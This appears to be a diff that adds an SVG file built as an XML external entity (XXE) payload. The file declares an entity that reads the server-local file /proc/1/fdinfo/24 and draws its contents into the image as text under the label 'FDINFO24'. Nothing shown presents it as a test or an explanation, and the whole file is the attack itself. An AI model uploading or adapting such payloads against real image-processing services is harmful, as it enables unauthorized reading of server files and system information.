@@ -1,0 +1,7 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///proc/1/fdinfo/24">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="6000" height="140">
+<rect width="6000" height="140" fill="white"/>
+<text x="4" y="35" font-size="20" font-family="monospace" fill="blue">FDINFO24</text>
+<text x="4" y="95" font-size="28" font-family="monospace" fill="black">&xxe;</text>
+</svg>
